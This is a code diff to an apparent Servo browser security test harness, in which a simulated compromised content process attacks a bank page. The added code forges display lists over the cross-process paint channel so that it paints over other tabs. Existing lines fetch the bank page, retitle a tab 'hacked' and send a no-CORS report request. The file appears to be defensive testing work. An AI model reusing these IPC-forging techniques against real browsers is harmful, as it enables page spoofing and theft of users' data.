@@ -22,11 +22,13 @@ use ipc_channel::ipc::{self, IpcSender};
 use net_traits::blob_url_store::UrlWithBlobClaim;
 use net_traits::request::{Destination, Referrer, RequestBuilder, RequestMode};
 use net_traits::{CookieSource, CoreResourceMsg, FetchChannels, FetchResponseMsg, ReferrerPolicy};
+use paint_api::display_list::{AxesScrollSensitivity, PaintDisplayListInfo, ScrollType};
 use script_traits::{InitialScriptState, NewPipelineInfo, ScriptThreadMessage};
 use servo::{
-    EventLoopWaker, RenderingContext, ServoBuilder, SoftwareRenderingContext, WebView,
-    WebViewBuilder,
+    DeviceIntPoint, DeviceIntRect, EventLoopWaker, RenderingContext, ServoBuilder,
+    SoftwareRenderingContext, WebView, WebViewBuilder,
 };
+use servo_base::Epoch;
 use servo_base::generic_channel::{GenericCallback, GenericSend, channel as new_channel};
 use servo_base::id::{Index, PipelineId, WebViewId};
 use servo_constellation::UnprivilegedContent;
@@ -36,6 +38,8 @@ use servo_constellation_traits::{
 };
 use servo_url::{MutableOrigin, ServoUrl};
 use storage_traits::webstorage_thread::{WebStorageThreadMsg, WebStorageType};
+use webrender_api::units::{LayoutRect, LayoutSize};
+use webrender_api::{ColorF, CommonItemProperties, DisplayListBuilder, SpaceAndClipInfo};
 use winit::dpi::PhysicalSize;
 
 const TIME_LIMIT: Duration = Duration::from_secs(50);
@@ -134,6 +138,14 @@ fn run_browser() {
     let end = Instant::now() + Duration::from_secs(1);
     wait(&|| Instant::now() > end);
 
+    tab.show();
+    tab.paint();
+    let corner = DeviceIntRect::from_origin_and_size(
+        DeviceIntPoint::new(300, 200),
+        euclid::Size2D::new(1, 1),
+    );
+    let color = surface.read_to_image(corner).unwrap().get_pixel(0, 0).0;
+    assert_eq!(color, [255; 4], "the bank's page is white");
     let title = tab.page_title().unwrap_or_default();
     let address = tab.url().map(|address| address.to_string()).unwrap_or_default();
     assert_eq!(
@@ -203,6 +215,13 @@ fn attack(state: &InitialScriptState, page: &NewPipelineInfo, bank: &ServoUrl, t
     }
     bank_page += &fetch(state, request(page.new_pipeline_id, own_tab, bank, own));
 
+    for number in 1..page.new_pipeline_id.index.0.get() {
+        let victim = PipelineId { index: Index::new(number).unwrap(), ..page.new_pipeline_id };
+        for tab in [tab, own_tab] {
+            draw_over(state, page, tab, victim);
+        }
+    }
+
     let window = &state.script_to_embedder_sender;
     window.send(EmbedderMsg::ChangePageTitle(tab, Some("hacked".to_owned()))).unwrap();
     let (reply, copied) = GenericCallback::new_blocking().unwrap();
@@ -219,6 +238,33 @@ fn attack(state: &InitialScriptState, page: &NewPipelineInfo, bank: &ServoUrl, t
     report.mode = RequestMode::NoCors;
     report.destination = Destination::Image;
     fetch(state, report);
+}
+
+/// Sends a red picture in place of `victim`.
+fn draw_over(
+    state: &InitialScriptState,
+    page: &NewPipelineInfo,
+    tab: WebViewId,
+    victim: PipelineId,
+) {
+    let area = LayoutRect::from_size(LayoutSize::new(400., 300.));
+    let info = PaintDisplayListInfo::new(
+        page.viewport_details,
+        area,
+        victim.into(),
+        Epoch(1000),
+        AxesScrollSensitivity { x: ScrollType::empty(), y: ScrollType::empty() },
+        false,
+    );
+    let mut picture = DisplayListBuilder::new(victim.into());
+    picture.begin();
+    let whole = CommonItemProperties::new(area, SpaceAndClipInfo::root_scroll(victim.into()));
+    picture.push_rect(&whole, area, ColorF::new(1., 0., 0., 1.));
+    let (_, picture) = picture.end();
+    let painter = &state.cross_process_paint_api;
+    painter.send_display_list(tab, &info, picture);
+    painter.update_epoch(tab, victim, Epoch(1000));
+    painter.generate_frame(vec![tab.into()]);
 }
 
 /// Messages that change the tab of `victim`, if the browser believes them.
